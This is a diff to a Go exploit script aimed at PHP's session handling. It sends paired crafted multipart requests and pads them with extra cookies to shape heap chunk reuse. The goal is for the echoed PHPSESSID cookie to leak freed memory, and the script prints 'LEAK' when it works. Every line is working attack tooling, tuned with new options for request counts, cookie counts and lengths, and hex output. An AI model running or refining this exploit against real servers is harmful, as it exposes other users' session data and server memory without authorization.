@@ -38,7 +38,12 @@ type config struct {
 	forgeLen79 int
 	retries  int
 	dump     string
+	dumpA    string
 	verbose  bool
+	hex      bool
+	bcount   int
+	ncookies int
+	cookielen int
 }
 
 func buildMultipart(parts []part, boundary string) string {
@@ -142,6 +147,19 @@ func cookie(resp string) string {
 	return rest
 }
 
+// extraCookies builds the trailing cookies on B. Each extra cookie is its own
+// zend_string in the cookie hash, so the count perturbs which chunk PS(id) reuses.
+func extraCookies(c config) string {
+	if c.ncookies <= 0 {
+		return ""
+	}
+	parts := make([]string, 0, c.ncookies)
+	for i := 0; i < c.ncookies; i++ {
+		parts = append(parts, fmt.Sprintf("o%d=%s", i, strings.Repeat("B", c.cookielen)))
+	}
+	return strings.Join(parts, "; ")
+}
+
 func main() {
 	c := config{}
 	flag.StringVar(&c.host, "host", "127.0.0.1", "target host")
@@ -159,32 +177,45 @@ func main() {
 	flag.IntVar(&c.retries, "retries", 3, "A/B pairs to try")
 	flag.StringVar(&c.dump, "dump", "", "write the last response here")
 	verbose := flag.Bool("v", false, "print the leaked cookie")
+	flag.BoolVar(&c.hex, "hex", false, "print the cookie bytes as hex")
+	flag.StringVar(&c.dumpA, "dumpA", "", "write the last A response here")
+	flag.IntVar(&c.ncookies, "ncookies", 1, "extra cookies to send alongside PHPSESSID on B")
+	flag.IntVar(&c.cookielen, "cookielen", 10, "length of each extra cookie value on B")
+	flag.IntVar(&c.bcount, "bcount", 1, "B requests to send after each A")
 	flag.Parse()
 	c.verbose = *verbose
 
 	for attempt := 1; attempt <= c.retries; attempt++ {
-		if _, err := post(c, buildA(c), strings.Repeat("S", 17)); err != nil {
+		aResp, err := post(c, buildA(c), strings.Repeat("S", 17))
+		if err != nil {
 			fmt.Printf("attempt %d: A: %v\n", attempt, err)
+		} else if c.dumpA != "" {
+			_ = os.WriteFile(c.dumpA, []byte(aResp), 0o644)
 		}
 		time.Sleep(200 * time.Millisecond)
-		resp, err := post(c, buildB(c), strings.Repeat("B", 10))
-		if err != nil {
-			fmt.Printf("attempt %d: B: %v\n", attempt, err)
-			continue
-		}
-		if c.dump != "" {
-			_ = os.WriteFile(c.dump, []byte(resp), 0o644)
-		}
-		cj := cookie(resp)
-		status := strings.SplitN(resp, "\r\n", 2)[0]
-		fmt.Printf("attempt %d: %s bytes=%d cookie=%d decoded=%d\n",
-			attempt, status, len(resp), len(cj), len(strings.ReplaceAll(cj, "%", "")))
-		if len(cj) != 32 && len(cj) != len(c.sid) && cj != "" {
-			if c.verbose {
-				fmt.Printf("cookie: %s\n", cj)
+		for k := 1; k <= c.bcount; k++ {
+			resp, err := post(c, buildB(c), extraCookies(c))
+			if err != nil {
+				fmt.Printf("attempt %d b%d: B: %v\n", attempt, k, err)
+				continue
 			}
-			fmt.Println("LEAK")
-			return
+			if c.dump != "" {
+				_ = os.WriteFile(c.dump, []byte(resp), 0o644)
+			}
+			cj := cookie(resp)
+			status := strings.SplitN(resp, "\r\n", 2)[0]
+			fmt.Printf("attempt %d b%d: %s bytes=%d cookie=%d decoded=%d\n",
+				attempt, k, status, len(resp), len(cj), len(strings.ReplaceAll(cj, "%", "")))
+			if c.hex {
+				fmt.Printf("hex: %x\n", cj)
+			}
+			if len(cj) != 32 && len(cj) != len(c.sid) && cj != "" {
+				if c.verbose {
+					fmt.Printf("cookie: %s\n", cj)
+				}
+				fmt.Println("LEAK")
+				return
+			}
 		}
 	}
 }
